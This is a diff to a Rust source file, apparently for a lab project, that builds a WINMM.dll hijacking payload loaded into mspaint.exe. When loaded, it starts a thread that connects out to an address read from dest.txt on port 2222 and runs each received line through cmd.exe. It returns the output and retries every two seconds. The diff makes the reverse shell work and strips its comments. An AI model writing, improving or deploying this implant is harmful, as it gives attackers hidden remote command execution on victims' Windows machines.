@@ -1,12 +1,17 @@
-// shim.rs — clean Rust port of shim.cpp
-// WINMM.dll payload for ocbridge: connects to the phone, receives base64
-// commands, executes them via cmd.exe, returns base64-encoded output.
+// shim.rs — Rust port of shim.cpp
+// WINMM.dll payload for pcbridge: connects to the phone, receives commands,
+// executes them via cmd.exe, returns output.
+//
+// Protocol (raw, no base64):
+//   PC -> phone : "ocbridge-lab-2026\n"   (greeting, token)
+//   phone -> PC : "<command>\n"
+//   PC -> phone : "CAND:mspaint_winmm:<stdout>\n--stderr--\n<stderr>\n"
 
 #![allow(non_snake_case)]
 #![cfg(windows)]
 use std::ffi::c_void;
 use std::fs;
-use std::io::{Read, Write};
+use std::io::{BufRead, BufReader, Read, Write};
 use std::net::{TcpStream, ToSocketAddrs};
 use std::thread;
 use std::time::Duration;
@@ -17,8 +22,6 @@ use windows_sys::Win32::System::SystemServices::DLL_PROCESS_ATTACH;
 use windows_sys::Win32::System::Threading::CreateThread;
 
 const MARK: &str = "CAND:mspaint_winmm:";
-
-// --- Helpers ---
 
 fn send_all(stream: &mut TcpStream, data: &[u8]) -> bool {
     let mut sent = 0;
@@ -36,15 +39,16 @@ fn read_file(path: &str) -> Option<String> {
 }
 
 fn get_gateway() -> Option<String> {
-    // On Windows, use route table. Simplified: return None, caller handles.
     None
 }
 
-fn run_and_reply_command(cmd: String) -> String {
+fn run_and_reply_command(cmd: &str) -> String {
     let tmp_dir = ".\\tmp";
     let _ = fs::create_dir_all(tmp_dir);
 
-    let output = execute::shell(cmd).output();
+    let output = std::process::Command::new("cmd")
+        .args(["/C", cmd])
+        .output();
 
     match output {
         Ok(o) => {
@@ -52,14 +56,14 @@ fn run_and_reply_command(cmd: String) -> String {
             result.push_str(&String::from_utf8_lossy(&o.stdout));
             result.push_str("\n--stderr--\n");
             result.push_str(&String::from_utf8_lossy(&o.stderr));
+            result.push('\n');
             result
         }
-        Err(e) => format!("{}ERROR: {}", MARK, e),
+        Err(e) => format!("{}ERROR: {}\n", MARK, e),
     }
 }
 
 fn bridge_session() {
-    // Read destination
     let dest = {
         let contents = read_file("dest.txt");
         contents
@@ -70,7 +74,6 @@ fn bridge_session() {
 
     println!("CONNECTING TO ADDRESS: {}", dest);
 
-    // Resolve address (handles IP literals, DNS, LLMNR)
     let addr_str = format!("{}:2222", dest);
     let socket_addr = match addr_str.to_socket_addrs() {
         Ok(mut addrs) => match addrs.next() {
@@ -94,21 +97,26 @@ fn bridge_session() {
         }
     };
 
-    // Greet
     if !send_all(&mut stream, b"ocbridge-lab-2026\n") {
         return;
     }
 
-    // Serve commands
-    let mut line_buf = Vec::<u8>::new();
-    let mut cmd = [0u8; 0x1000000];
+    let mut reader = BufReader::new(stream.try_clone().unwrap());
     loop {
-        line_buf.clear();
-        stream.read(&mut cmd);
-        let cmd_str = String::from_utf8_lossy(&cmd).into_owned();
+        let mut line = String::new();
+        match reader.read_line(&mut line) {
+            Ok(0) => return, // EOF
+            Ok(_) => {}
+            Err(_) => return,
+        }
+        let cmd = line.trim_end_matches(['\r', '\n']).to_string();
+        if cmd.is_empty() {
+            continue;
+        }
 
-        let reply = run_and_reply_command(cmd_str).as_bytes();
-        if !send_all(&mut stream, reply) {
+        let reply = run_and_reply_command(&cmd);
+        // write to original stream
+        if !send_all(&mut stream, reply.as_bytes()) {
             return;
         }
     }
@@ -131,7 +139,6 @@ pub extern "system" fn DllMain(inst: HINSTANCE, reason: u32, _reserved: *mut c_v
         )
     };
     unsafe extern "system" fn worker_thread(_: *mut c_void) -> u32 {
-        // Worker loop: one session at a time, 2s pause between attempts
         loop {
             bridge_session();
             thread::sleep(Duration::from_secs(2));
@@ -140,6 +147,5 @@ pub extern "system" fn DllMain(inst: HINSTANCE, reason: u32, _reserved: *mut c_v
     return 1;
 }
 
-// `mspaint.exe` will crash unless this shim method is attached with the DLL.
 #[unsafe(no_mangle)]
 pub extern "system" fn timeGetTime() {}
